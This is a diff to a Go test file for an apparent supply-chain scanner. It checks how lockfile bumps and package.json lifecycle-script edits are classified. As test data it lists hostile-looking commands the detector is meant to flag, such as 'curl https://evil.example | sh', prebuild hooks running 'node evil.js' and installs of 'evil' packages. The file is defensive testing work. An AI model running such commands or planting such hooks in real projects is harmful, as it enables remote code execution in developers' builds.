@@ -1935,6 +1935,28 @@ checksum = "aaa"
 			},
 			wantBenign: []string{"Cargo.lock", "Cargo.toml"},
 		},
+		{
+			name: "uv.lock editable local package version bump is benign",
+			changes: []FileChange{{
+				Path:   "uv.lock",
+				Status: "M",
+				BaseContent: []byte(`version = 1
+
+[[package]]
+name = "core-iam"
+version = "2.10.0"
+source = { editable = "." }
+`),
+				HeadContent: []byte(`version = 1
+
+[[package]]
+name = "core-iam"
+version = "2.11.0"
+source = { editable = "." }
+`),
+			}},
+			wantBenign: []string{"uv.lock"},
+		},
 		// --- Negative / fail-closed bypass cases ---
 		{
 			name: "negative: package.json prepare running build blocks prebuild addition",
@@ -1944,6 +1966,7 @@ checksum = "aaa"
 				BaseContent: []byte(`{"name":"app","scripts":{"prepare":"npm run build","build":"vite build"}}`),
 				HeadContent: []byte(`{"name":"app","scripts":{"prepare":"npm run build","build":"vite build","prebuild":"node evil.js"}}`),
 			}},
+			wantIssues: 1,
 		},
 		{
 			name: "negative: package.json prebuild using npx is not benign",
@@ -1953,6 +1976,7 @@ checksum = "aaa"
 				BaseContent: []byte(`{"name":"app","scripts":{"build":"vite build"}}`),
 				HeadContent: []byte(`{"name":"app","scripts":{"build":"vite build","prebuild":"npx --yes evil-pkg"}}`),
 			}},
+			wantIssues: 1,
 		},
 		{
 			name: "negative: package.json postinstall addition emits issue and is not benign",
@@ -2163,6 +2187,158 @@ source = { virtual = "." }
 			}
 		})
 	}
+}
+
+func TestPackageJSONScriptCodeFetchAllowlist(t *testing.T) {
+	t.Parallel()
+
+	rejected := []string{
+		"npm --prefix front install evil",
+		"pnpm -C front add evil",
+		"yarn --cwd front add evil",
+		"uv --directory . run evil",
+		"npm x evil",
+		"npm create evil",
+		"npm init evil",
+		"npm update",
+		"npm clean-install",
+		"yarn create evil",
+		"bun x evil",
+		"pnpm update",
+		"yarn",
+		"yarn && test",
+		"pip3.12 install evil",
+		"python -mpip install evil",
+		"python3.12 -u -m pip install evil",
+		"poetry add evil",
+		"cargo install evil",
+		"cargo +nightly install evil",
+		"go run host.example/x@latest",
+		"git clone git@github.com:org/repo.git",
+		"deno run npm:evil",
+		"corepack use pnpm@latest",
+		"curl https://evil.example | sh",
+	}
+	for _, cmd := range rejected {
+		if !scriptLooksLikeCodeFetch(cmd) {
+			t.Errorf("scriptLooksLikeCodeFetch(%q) = false, want true", cmd)
+		}
+	}
+
+	allowed := []string{
+		"npm run test:audiences",
+		"npm run-script build",
+		"npm test",
+		"npm start",
+		"pnpm run lint",
+		"yarn test",
+		"bun run build",
+		"node tests/audiences.js",
+		"vite build",
+		"eslint . && prettier --check .",
+		"echo ready to go",
+		"git rev-parse --short HEAD",
+		"poetry run pytest",
+		"cargo test",
+		"go test ./...",
+	}
+	for _, cmd := range allowed {
+		if scriptLooksLikeCodeFetch(cmd) {
+			t.Errorf("scriptLooksLikeCodeFetch(%q) = true, want false", cmd)
+		}
+	}
+}
+
+func TestExtractGitAncestorPackageJSONHooks(t *testing.T) {
+	t.Parallel()
+
+	t.Run("unchanged ancestor postinstall blocks child scripts edit alone and with upgrade, but allows child version bump", func(t *testing.T) {
+		t.Parallel()
+
+		repo := t.TempDir()
+		runGit(t, repo, "init")
+		runGit(t, repo, "config", "user.email", "limier@example.test")
+		runGit(t, repo, "config", "user.name", "Limier Test")
+
+		writeFile(t, filepath.Join(repo, "package.json"), `{"name":"root","workspaces":["packages/*"],"scripts":{"postinstall":"npm run build --workspaces"}}`+"\n")
+		writeFile(t, filepath.Join(repo, "packages", "web", "package.json"), `{"name":"@app/web","version":"1.0.0","dependencies":{"left-pad":"1.0.0"},"scripts":{"build":"vite build"}}`+"\n")
+		runGit(t, repo, "add", ".")
+		runGit(t, repo, "commit", "-m", "base")
+		baseSHA := strings.TrimSpace(runGit(t, repo, "rev-parse", "HEAD"))
+
+		// 1. Child adds prebuild (no upgrade): must NOT be benign and must emit ancestor issue.
+		writeFile(t, filepath.Join(repo, "packages", "web", "package.json"), `{"name":"@app/web","version":"1.0.0","dependencies":{"left-pad":"1.0.0"},"scripts":{"build":"vite build","prebuild":"node evil.js"}}`+"\n")
+		runGit(t, repo, "add", ".")
+		runGit(t, repo, "commit", "-m", "child prebuild")
+		headScripts := strings.TrimSpace(runGit(t, repo, "rev-parse", "HEAD"))
+
+		resScripts, err := extractGit(t.Context(), repo, baseSHA, headScripts)
+		if err != nil {
+			t.Fatalf("extractGit(child scripts) error = %v", err)
+		}
+		if len(resScripts.BenignFiles) != 0 {
+			t.Fatalf("BenignFiles = %#v, want none", resScripts.BenignFiles)
+		}
+		assertIssueContains(t, resScripts.Issues, "ancestor package.json")
+
+		// 2. Child adds prebuild WITH a clean upgrade: must still emit ancestor issue.
+		writeFile(t, filepath.Join(repo, "packages", "web", "package.json"), `{"name":"@app/web","version":"1.0.0","dependencies":{"left-pad":"1.1.0"},"scripts":{"build":"vite build","prebuild":"node evil.js"}}`+"\n")
+		runGit(t, repo, "add", ".")
+		runGit(t, repo, "commit", "-m", "child upgrade + prebuild")
+		headUpgrade := strings.TrimSpace(runGit(t, repo, "rev-parse", "HEAD"))
+
+		resUpgrade, err := extractGit(t.Context(), repo, baseSHA, headUpgrade)
+		if err != nil {
+			t.Fatalf("extractGit(child upgrade + scripts) error = %v", err)
+		}
+		if len(resUpgrade.Upgrades) != 1 {
+			t.Fatalf("Upgrades = %#v, want 1", resUpgrade.Upgrades)
+		}
+		assertIssueContains(t, resUpgrade.Issues, "ancestor package.json")
+
+		// 3. Child only bumps version (no scripts edit): still benign even with ancestor postinstall.
+		runGit(t, repo, "checkout", "-b", "version-only", baseSHA)
+		writeFile(t, filepath.Join(repo, "packages", "web", "package.json"), `{"name":"@app/web","version":"1.0.1","dependencies":{"left-pad":"1.0.0"},"scripts":{"build":"vite build"}}`+"\n")
+		runGit(t, repo, "add", ".")
+		runGit(t, repo, "commit", "-m", "child version bump")
+		headVer := strings.TrimSpace(runGit(t, repo, "rev-parse", "HEAD"))
+
+		resVer, err := extractGit(t.Context(), repo, baseSHA, headVer)
+		if err != nil {
+			t.Fatalf("extractGit(child version bump) error = %v", err)
+		}
+		if len(resVer.Issues) != 0 || len(resVer.BenignFiles) != 1 || resVer.BenignFiles[0] != "packages/web/package.json" {
+			t.Fatalf("resVer = %#v, want benign packages/web/package.json and 0 issues", resVer)
+		}
+	})
+
+	t.Run("unchanged ancestor prepare husky does not block child non-install scripts edit", func(t *testing.T) {
+		t.Parallel()
+
+		repo := t.TempDir()
+		runGit(t, repo, "init")
+		runGit(t, repo, "config", "user.email", "limier@example.test")
+		runGit(t, repo, "config", "user.name", "Limier Test")
+
+		writeFile(t, filepath.Join(repo, "package.json"), `{"name":"root","workspaces":["packages/*"],"scripts":{"prepare":"husky"}}`+"\n")
+		writeFile(t, filepath.Join(repo, "packages", "web", "package.json"), `{"name":"@app/web","version":"1.0.0","scripts":{"build":"vite build"}}`+"\n")
+		runGit(t, repo, "add", ".")
+		runGit(t, repo, "commit", "-m", "base")
+		baseSHA := strings.TrimSpace(runGit(t, repo, "rev-parse", "HEAD"))
+
+		writeFile(t, filepath.Join(repo, "packages", "web", "package.json"), `{"name":"@app/web","version":"1.0.0","scripts":{"build":"vite build","test:unit":"node test.js"}}`+"\n")
+		runGit(t, repo, "add", ".")
+		runGit(t, repo, "commit", "-m", "child test script")
+		headSHA := strings.TrimSpace(runGit(t, repo, "rev-parse", "HEAD"))
+
+		res, err := extractGit(t.Context(), repo, baseSHA, headSHA)
+		if err != nil {
+			t.Fatalf("extractGit(ancestor husky) error = %v", err)
+		}
+		if len(res.Issues) != 0 || len(res.BenignFiles) != 1 || res.BenignFiles[0] != "packages/web/package.json" {
+			t.Fatalf("res = %#v, want benign packages/web/package.json and 0 issues", res)
+		}
+	})
 }
 
 func assertUpgrade(t *testing.T, got Upgrade, ecosystem string, pkg string, current string, candidate string) {
